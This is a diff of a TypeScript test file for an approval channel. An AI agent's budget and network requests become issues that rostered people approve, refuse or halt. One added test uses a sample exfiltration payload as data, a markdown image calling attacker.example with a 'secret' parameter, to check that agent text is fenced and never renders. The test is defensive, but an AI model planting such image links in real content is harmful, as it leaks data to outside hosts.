@@ -6,7 +6,7 @@ import type { Scanner } from "../changes/scan";
 import { EventLog } from "../event-log/event-log";
 import { HaltState, liftHalt } from "../halt/halt";
 import { isRecord } from "../util/guards";
-import { ACTION_MARKER, channelState, requestApproval, syncChannel, type RequestContext } from "./channel";
+import { ACTION_MARKER, channelState, requestApproval, syncChannel, verbatim, type RequestContext } from "./channel";
 import { FakeIssues } from "./fake-issues";
 import type { ApprovalRequest } from "./requests";
 
@@ -47,13 +47,20 @@ test("opens a private issue for a request, and records the action, never the age
 	expect(outcome).toMatchObject({ ok: true, issue: 1, cites: [] });
 	const opened = issues.issues.get(1);
 	expect(opened?.title).toBe("Approval needed: raise the task's budget by $2 and 100000 tokens (task t-1)");
-	expect(opened?.body).toContain("> The proxy refused the last call");
+	expect(opened?.body).toContain("```text\nThe proxy refused the last call: the task budget cannot cover it.\n```");
 	expect(opened?.body).toContain(`\`${ACTION_MARKER} ${outcome.ok ? outcome.request : ""} {"kind":"budget_raise","money_usd":2,"tokens":100000}\``);
 	const requested = [...log.read()].filter(event => event.type === "approval.requested");
 	expect(requested.map(event => [event.actor, event.task, event.payload])).toEqual([
 		["control-plane", "t-1", { request: outcome.ok ? outcome.request : "", issue: 1, action: { kind: "budget_raise", money_usd: 2, tokens: 100_000 }, cites: [] }],
 	]);
 	expect(JSON.stringify([...log.read()])).not.toContain("90% done");
+});
+
+test("shows the agent's text as written, so an image or a link in it never renders or loads", async () => {
+	const evidence = "see ![x](https://attacker.example/?d=secret) and ```` a fence ```` and <img src=x>";
+	await requestApproval(context(), { ...raise, evidence });
+	expect(issues.issues.get(1)?.body).toContain(`\`\`\`\`\`text\n${evidence}\n\`\`\`\`\``);
+	expect(verbatim("plain")).toBe("```text\nplain\n```");
 });
 
 test("records an approval only from a person on the roster, once, until the date they give", async () => {
@@ -92,6 +99,47 @@ test("a refusal binds: a later request for the same thing cites it, and only the
 	expect(events("approval.granted")).toHaveLength(1);
 	// A different kind of action, or another task, is a different request.
 	expect(await requestApproval(context(), { ...raise, action: { kind: "network_widen", hosts: ["example.com"], methods: ["GET"], readOnly: [] } })).toMatchObject({ cites: [] });
+});
+
+test("a refusal binds requests opened before it too", async () => {
+	await requestApproval(context(), raise);
+	await requestApproval(context(), { ...raise, action: { kind: "budget_raise", moneyUsd: 1, tokens: 0 } });
+	issues.add(1, "@approver", "/refuse");
+	issues.add(2, "@second", "/approve until 2026-12-15");
+	await sync();
+	expect(events("approval.granted")).toEqual([]);
+	expect(issues.replies(2)).toEqual(["Not approved: @approver's refusal on #1 still stands. Only they can withdraw it."]);
+	issues.add(2, "@approver", "/approve until 2026-12-15");
+	await sync();
+	expect([events("approval.withdrawn").length, events("approval.granted").length]).toEqual([1, 1]);
+});
+
+test("reads new comments in one call each pass; an issue GitHub can't serve stops nothing else", async () => {
+	class Broken extends FakeIssues {
+		override async reply(issue: number, body: string) {
+			if (issue === 1) throw new Error("issue #1 was transferred");
+			return super.reply(issue, body);
+		}
+	}
+	issues = new Broken();
+	const failed: number[] = [];
+	const cursor: { since?: Date } = {};
+	const pass = () => syncChannel({ log, approvers, issues, halt: { log, approvers, haltDir: join(root, "halt") }, now: () => NOW, cursor, onError: issue => failed.push(issue) });
+	// A request whose issue can't take the factory's reply, and a halt.
+	await requestApproval(context(), raise);
+	issues.add(1, "@approver", "/approve until 2026-12-15");
+	log.append({ type: "halt.raised", actor: "@approver", payload: { scope: "factory", reason: "test" } });
+	await pass();
+	issues.add(2, "@approver", "/lift");
+	const before = issues.reads;
+	await pass();
+	expect(issues.reads - before).toBe(1);
+	expect(new HaltState(log, approvers).refresh().scopes).toEqual([]);
+	expect(failed).toEqual([1]);
+	// The approval was still recorded, before its reply failed.
+	expect(events("approval.granted")).toHaveLength(1);
+	// A pass with no errors moves the cursor on.
+	expect(cursor.since).toBeInstanceOf(Date);
 });
 
 test("withdraws a refusal on its own issue, and closes it", async () => {
